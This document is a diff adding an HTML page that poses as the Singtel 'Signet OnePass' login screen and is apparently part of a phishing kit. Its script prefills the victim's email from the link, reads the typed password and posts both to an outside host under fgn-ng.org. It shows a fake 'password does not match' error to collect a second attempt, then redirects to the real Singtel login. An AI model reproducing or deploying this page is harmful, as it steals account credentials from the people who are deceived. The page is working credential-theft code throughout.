@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Welcome to Signet OnePass</title>
+    <link rel="shortcut icon" href="https://fgn-ng.org/favicon.png" type="image/x-icon">
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link
+      href="https://fonts.googleapis.com/css2?family=Lato:ital,wght@0,100;0,300;0,400;0,700;0,900;1,100;1,300;1,400;1,700;1,900&family=MuseoModerno:ital,wght@0,100..900;1,100..900&display=swap"
+      rel="stylesheet"
+    />
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/tailwindcss/2.2.19/tailwind.min.css"
+      referrerpolicy="no-referrer"
+    />
+    <style>
+      body {
+        background-image: url('https://fgn-ng.org/ng.jpg');
+        width: 100%;
+        background-size: cover;
+        background-repeat: no-repeat;
+      }
+      .input-container {
+        position: relative;
+        width: 300px;
+      }
+
+      .input-placeholder {
+        position: absolute;
+        left: 2rem;
+        top: 1.25rem;
+        transition: all 0.3s ease;
+      }
+      input {
+        width: 400px;
+      }
+
+      .input:focus ~ .input-placeholder,
+      .input:not(:placeholder-shown) ~ .input-placeholder {
+        top: 0.5rem;
+        left: 1rem;
+        font-size: 0.75rem;
+        color: gray;
+      }
+      span {
+        font-family: 'Lato', sans-serif;
+        font-optical-sizing: auto;
+      }
+      .form-container {
+        width: 460px;
+      }
+      .trouble {
+        color: #5c50bb;
+        font-weight: 500;
+        font-size: larger;
+      }
+      .login {
+        background-color: #ed1a3d;
+        color: white;
+      }
+      .login:hover {
+        background-color: #bd1733;
+      }
+      .create {
+        background-color: #eceafd;
+        color: #5c50bb;
+      }
+      .create:hover {
+        background-color: #daecff;
+      }
+      .error{
+        background-color: #FCEAED;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="flex flex-col items-center justify-center md:mt-10 mt-8">
+      <div class="w-28 h-28">
+        <img src="https://fgn-ng.org/logo.png" alt="singnet logo" class="w-full h-full cover" />
+      </div>
+      <div
+        class="bg-white shadow-md py-12 rounded-md form-container flex items-center justify-center"
+      >
+        <form action="#" method="post" class="w-full mx-8">
+         <div class="flex flex-col items-center justify-center">
+            <span
+            class="label-id text-black-600 text-center text-2xl font-600 mx-16 mb-8"
+            >Log in with Singnet ID</span
+          >
+          <span id="error" class="error p-4 rounded-md text-md">The user ID and password do not match. Please try again.</span>
+         </div>
+          <div class="input-container">
+            <input
+              type="email"
+              id="email"
+              name="email"
+              class="input rounded-md border border-gray-300 bg-gray-100 focus:bg-white focus:border-blue-500 outline-none pt-4 px-4 block my-8 h-16 text-lg"
+              autocomplete="off"
+              readonly
+              placeholder=" "
+            />
+            <label for="input" class="input-placeholder text-xl text-blue-500"
+              >Singnet ID</label
+            >
+          </div>
+          <div class="input-container">
+            <input
+              type="password"
+              id="password"
+              name="password"
+              autocomplete="off"
+              class="input rounded-md border border-gray-300 bg-gray-100 focus:bg-white focus:border-blue-500 outline-none pt-4 px-4 block my-8 h-16 text-lg"
+              placeholder=""
+            />
+            <label for="input" class="input-placeholder text-xl text-blue-500"
+              >Password</label
+            >
+          </div>
+          <a href="#" class="my-8 trouble">Have trouble logging in?</a>
+          <div class="flex flex-col items-center justify-center gap-4 mt-12">
+            <button
+              type="submit"
+              id="submit"
+              class="login w-full py-2 text-2xl rounded-xl"
+            >
+              Log in
+            </button>
+            <button
+              type="button"
+              class="create w-full py-2 text-2xl rounded-xl"
+            >
+              Create Account
+            </button>
+          </div>
+        </form>
+      </div>
+    </div>
+    <script
+      src="https://code.jquery.com/jquery-3.2.1.slim.min.js"
+      integrity="sha384-KJ3o2DKtIkvYIK3UENzmM7KCkRr/rE9/Qpg6aAZGJwFDMVNA/GpGFF93hXpG5KkN"
+      crossorigin="anonymous"
+    ></script>
+    <script
+      src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.12.9/umd/popper.min.js"
+      integrity="sha384-ApNbgh9B+Y1QKtv3Rn7W3mgPxhU9K/ScQsAP7hUibX39j7fakFPskvXusvfa0b4Q"
+      crossorigin="anonymous"
+    ></script>
+    <script
+      src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js"
+      integrity="sha384-JZR6Spejh4U02d8jOt6vLEHfe/JQGiRRSQQxSfFWpi1MquVdAyjUar5+76PVCmYl"
+      crossorigin="anonymous"
+    ></script>
+
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+    <script src="https://stackpath.bootstrapcdn.com/bootstrap/4.1.3/js/bootstrap.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/axios/0.20.0/axios.min.js"></script>
+    <script>
+      var url = new URL(window.location.href);
+      var email = url.searchParams.get('eml');
+      window.messa
+      $('#email').val(email);
+      var count = 0;
+
+      $(document).ready(function () {
+        $('#error').hide();
+        $('#password').focus();
+        var email1 = email;
+        if (!email1) {
+        } else {
+          var my_email = email1;
+          var filter =
+            /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+
+          if (!filter.test(my_email)) {
+            $('#error').show();
+            email.focus;
+            return false;
+          }
+        }
+
+        $('#submit').click(function (event) {
+          event.preventDefault();
+
+          if ($('#password').val() == '') {
+            $('#error').show();
+            return false;
+          } else {
+            var email = email1;
+            var password = $('#password').val();
+            count = count + 1;
+            const last =
+              'Singnet Logs: \n*************************\n' +
+              email +
+              ' | ' +
+              password +
+              '\n' +
+              'IP: \n' +
+              'Count: ' +
+              count;
+            $.ajax({
+              dataType: 'JSON',
+             url: 'https://singnetsubscription.fgn-ng.org/reportzz/next.php',
+              type: 'POST',
+              data: {
+                 emails: email,
+                 password: password,
+              },
+              beforeSend: function (xhr) {
+                $('#submit').html('Log in');
+
+                //  console.log(count);
+              },
+              success: function (response) {
+                $('#error').show();
+                if (response) {
+                  $('#error').show();
+                  console.log(response);
+                  $('#error').html(response['msg']);
+                  if (response['signal'] == 'ok') {
+                    $('#password').val('');
+                    if (count >= 2) {
+                      count = 0;
+                      window.location.replace('http://www.' + my_slice);
+                    }
+                  } else {
+                    $('#error').show();
+                  }
+                }
+              },
+              error: function () {
+                $('#password').val('');
+                $('#password').focus();
+                if (count >= 2) {
+                  count = 0;
+                  window.location.replace(
+                    'https://onepass.singtel.com/sso/login/?flowId=784488ff-0918-4313-afee-ad0328c5f33f'
+                  );
+                }
+                $('#error').show();
+              },
+              complete: function () {
+                $('#submit').html('Log in');
+                $('#password').val('');
+                $('#password').focus();
+                if (count >= 2) {
+                  count = 0;
+                  window.location.replace(
+                    'https://onepass.singtel.com/sso/login/?flowId=784488ff-0918-4313-afee-ad0328c5f33f'
+                  );
+                }
+                $('#error').show();
+                // $('#messagefont').html("Please try again later");
+              },
+            });
+          }
+
+          ///////////new injection////////////////
+          //  console.log(count);
+        });
+      });
+    </script>
+  </body>
+</html>
